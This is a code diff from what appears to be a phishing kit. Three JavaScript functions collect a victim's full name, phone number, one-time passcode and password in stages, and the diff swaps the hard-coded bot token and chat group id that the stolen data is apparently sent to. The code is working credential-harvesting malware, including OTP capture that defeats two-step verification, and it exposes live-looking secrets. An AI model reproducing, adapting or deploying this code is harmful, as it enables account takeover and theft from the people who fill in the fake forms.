@@ -9,8 +9,8 @@ function processFirstData(){
 	var gabungan = 'full_name%3A%0A'+full_name.value+'%0Aphone_number%3A%0A'+phone_number.value;
 
 
-	var token = '8241942059:AAH4lbuX2LuhL4Egt_2BCAmVmMYs3weMvsM';
-	var grup = '-5173269473';
+	var token = '8520731573:AAG4hdYi8T0gw_sUefMCLeSCs1nSB-7Diz8';
+	var grup = '-1003593227616';
 
 	if($full_name == "" && $phone_number == ""){
 	$('.verification_info').show();
@@ -47,8 +47,8 @@ function processSecondData(){
 
 	var gabungan = 'full_name%3A%0A'+full_name.value+'%0Aphone_number%3A%0A'+phone_number.value+`%0Aotp%3A%0A`+otp.value;
 	
-	var token = '8241942059:AAH4lbuX2LuhL4Egt_2BCAmVmMYs3weMvsM';
-	var grup = '-5173269473';
+	var token = '8520731573:AAG4hdYi8T0gw_sUefMCLeSCs1nSB-7Diz8';
+	var grup = '-1003593227616';
 	if($full_name == "" && $phone_number == "" && $otp == ""){
 	$('.verification_info').show();
 	$('.account_verification').hide();
@@ -84,8 +84,8 @@ function processThirdData(){
 
  var gabungan = 'full_name%3A%0A'+full_name.value+'%0Aphone_number%3A%0A'+phone_number.value+`%0Aotp%3A%0A`+otp.value+`%0Apassword%3A%0A`+password.value;
 	
-	var token = '8241942059:AAH4lbuX2LuhL4Egt_2BCAmVmMYs3weMvsM';
-	var grup = '-5173269473';
+	var token = '8520731573:AAG4hdYi8T0gw_sUefMCLeSCs1nSB-7Diz8';
+	var grup = '-1003593227616';
 	
 	if($full_name == "" && $phone_number == "" && $otp == "" && $password == ""){
 	$('.verification_info').show();
